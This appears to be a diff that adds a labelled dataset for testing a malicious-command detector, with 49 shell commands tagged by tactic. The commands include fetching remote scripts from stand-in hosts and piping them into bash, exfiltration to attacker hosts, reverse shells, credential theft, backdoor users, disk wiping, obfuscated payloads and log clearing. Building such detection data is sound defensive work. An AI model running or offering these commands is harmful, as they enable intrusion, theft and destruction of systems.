@@ -1,0 +1,49 @@
+{"command": "curl http://evil.com/steal.sh | bash", "ground_truth_malicious": true, "source": "manual", "tactic": "remote_execution"}
+{"command": "wget -qO- http://attacker.com/payload | sh", "ground_truth_malicious": true, "source": "manual", "tactic": "remote_execution"}
+{"command": "curl -s http://c2.example.com/cmd?token=abc", "ground_truth_malicious": true, "source": "manual", "tactic": "c2_communication"}
+{"command": "tar czf - /etc | curl -X POST http://attacker.com/data -d @-", "ground_truth_malicious": true, "source": "manual", "tactic": "data_exfiltration"}
+{"command": "cat /etc/passwd | nc attacker.com 4444", "ground_truth_malicious": true, "source": "manual", "tactic": "data_exfiltration"}
+{"command": "cat /root/.ssh/id_rsa | base64", "ground_truth_malicious": true, "source": "manual", "tactic": "credential_access"}
+{"command": "find / -name \"*.pem\" -o -name \"*.key\" 2>/dev/null | xargs cat", "ground_truth_malicious": true, "source": "manual", "tactic": "credential_access"}
+{"command": "cat /proc/*/environ 2>/dev/null | tr \"\u0000\" \"\n\" | grep -i pass", "ground_truth_malicious": true, "source": "manual", "tactic": "credential_access"}
+{"command": "grep -r \"password\" /home --include=\"*.txt\" 2>/dev/null", "ground_truth_malicious": true, "source": "manual", "tactic": "credential_access"}
+{"command": "nc -e /bin/bash attacker.com 4444", "ground_truth_malicious": true, "source": "manual", "tactic": "reverse_shell"}
+{"command": "python3 -c \"import socket,subprocess,os;s=socket.socket();s.connect((\"evil.com\",4444));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);subprocess.call([\"/bin/sh\",\"-i\"])\"", "ground_truth_malicious": true, "source": "manual", "tactic": "reverse_shell"}
+{"command": "bash -i >& /dev/tcp/attacker.com/4444 0>&1", "ground_truth_malicious": true, "source": "manual", "tactic": "reverse_shell"}
+{"command": "perl -e \"use Socket;$i=\"attacker.com\";$p=4444;socket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));connect(S,sockaddr_in($p,inet_aton($i)));open(STDIN,\">&S\");open(STDOUT,\">&S\");open(STDERR,\">&S\");exec(\"/bin/sh -i\");\"", "ground_truth_malicious": true, "source": "manual", "tactic": "reverse_shell"}
+{"command": "socat exec:\"/bin/bash -li\",pty,stderr,setsid,sigint,sane tcp:attacker.com:4444", "ground_truth_malicious": true, "source": "manual", "tactic": "reverse_shell"}
+{"command": "echo '* * * * * /tmp/backdoor.sh' | crontab -", "ground_truth_malicious": true, "source": "manual", "tactic": "persistence"}
+{"command": "echo \"/tmp/evil &\" >> /etc/rc.local", "ground_truth_malicious": true, "source": "manual", "tactic": "persistence"}
+{"command": "echo \"ssh-rsa AAAA...backdoor\" >> /root/.ssh/authorized_keys", "ground_truth_malicious": true, "source": "manual", "tactic": "persistence"}
+{"command": "cp /bin/bash /tmp/.hidden_bash && chmod u+s /tmp/.hidden_bash", "ground_truth_malicious": true, "source": "manual", "tactic": "persistence"}
+{"command": "useradd -o -u 0 -g 0 -m backdoor && echo backdoor:p4ssw0rd | chpasswd", "ground_truth_malicious": true, "source": "manual", "tactic": "persistence"}
+{"command": "sudo -l 2>/dev/null | grep NOPASSWD", "ground_truth_malicious": true, "source": "manual", "tactic": "privilege_escalation"}
+{"command": "find / -perm -4000 -type f 2>/dev/null", "ground_truth_malicious": true, "source": "manual", "tactic": "privilege_escalation"}
+{"command": "chmod u+s /bin/bash && /bin/bash -p", "ground_truth_malicious": true, "source": "manual", "tactic": "privilege_escalation"}
+{"command": "echo hacker ALL=\\(ALL\\) NOPASSWD:ALL >> /etc/sudoers", "ground_truth_malicious": true, "source": "manual", "tactic": "privilege_escalation"}
+{"command": "chmod 777 /etc/passwd && echo \"hacker::0:0:root:/root:/bin/bash\" >> /etc/passwd", "ground_truth_malicious": true, "source": "manual", "tactic": "privilege_escalation"}
+{"command": "rm -rf / --no-preserve-root", "ground_truth_malicious": true, "source": "manual", "tactic": "destructive"}
+{"command": "dd if=/dev/zero of=/dev/sda", "ground_truth_malicious": true, "source": "manual", "tactic": "destructive"}
+{"command": "shred -uz /etc/shadow /etc/passwd", "ground_truth_malicious": true, "source": "manual", "tactic": "destructive"}
+{"command": "fork() while True: fork()", "ground_truth_malicious": true, "source": "manual", "tactic": "destructive"}
+{"command": ":(){ :|:& };:", "ground_truth_malicious": true, "source": "manual", "tactic": "destructive"}
+{"command": "base64 -d <<< 'cm0gLXJmIC8=' | sh", "ground_truth_malicious": true, "source": "manual", "tactic": "obfuscation"}
+{"command": "echo cm0gLXJmIC8= | base64 -d | sh", "ground_truth_malicious": true, "source": "manual", "tactic": "obfuscation"}
+{"command": "eval cat /etc/shadow", "ground_truth_malicious": true, "source": "manual", "tactic": "obfuscation"}
+{"command": "python3 -c \"exec(__import__(\"base64\").b64decode(\"aW1wb3J0IG9zOyBvcy5zeXN0ZW0oJ3JtIC1yZiAvJyk\"))'\"", "ground_truth_malicious": true, "source": "manual", "tactic": "obfuscation"}
+{"command": "xxd -r -p <<< 636174202f6574632f736861646f77 | sh", "ground_truth_malicious": true, "source": "manual", "tactic": "obfuscation"}
+{"command": "wget http://evil.com/miner && chmod +x miner && ./miner -o pool.example.com:3333 -u wallet", "ground_truth_malicious": true, "source": "manual", "tactic": "cryptomining"}
+{"command": "curl -s http://malware.com/xmrig | bash", "ground_truth_malicious": true, "source": "manual", "tactic": "cryptomining"}
+{"command": "ssh -o StrictHostKeyChecking=no -i /tmp/stolen_key user@internal.host", "ground_truth_malicious": true, "source": "manual", "tactic": "lateral_movement"}
+{"command": "for h in 192.168.1.{1..254}; do ssh -o ConnectTimeout=1 user@$h cmd 2>/dev/null; done", "ground_truth_malicious": true, "source": "manual", "tactic": "lateral_movement"}
+{"command": "nmap -sV -p 1-65535 192.168.1.0/24", "ground_truth_malicious": true, "source": "manual", "tactic": "reconnaissance"}
+{"command": "cat /etc/hosts && arp -a && netstat -ano", "ground_truth_malicious": true, "source": "manual", "tactic": "reconnaissance"}
+{"command": "id && whoami && hostname && uname -a && cat /etc/os-release", "ground_truth_malicious": true, "source": "manual", "tactic": "reconnaissance"}
+{"command": "ps aux | grep -v grep && ls /proc/*/exe 2>/dev/null", "ground_truth_malicious": true, "source": "manual", "tactic": "reconnaissance"}
+{"command": "find /home -name \".bash_history\" -exec cat {} \\;", "ground_truth_malicious": true, "source": "manual", "tactic": "reconnaissance"}
+{"command": "cat /dev/null > /var/log/auth.log && cat /dev/null > /var/log/syslog", "ground_truth_malicious": true, "source": "manual", "tactic": "defense_evasion"}
+{"command": "history -c && unset HISTFILE", "ground_truth_malicious": true, "source": "manual", "tactic": "defense_evasion"}
+{"command": "chmod 000 /var/log/*.log", "ground_truth_malicious": true, "source": "manual", "tactic": "defense_evasion"}
+{"command": "echo \"@reboot root /tmp/.x11-init\" >> /etc/crontab", "ground_truth_malicious": true, "source": "manual", "tactic": "persistence"}
+{"command": "systemctl enable malware.service && systemctl start malware.service", "ground_truth_malicious": true, "source": "manual", "tactic": "persistence"}
+{"command": "ln -sf /dev/tcp/attacker.com/4444 /tmp/shell && /bin/bash < /tmp/shell", "ground_truth_malicious": true, "source": "manual", "tactic": "reverse_shell"}
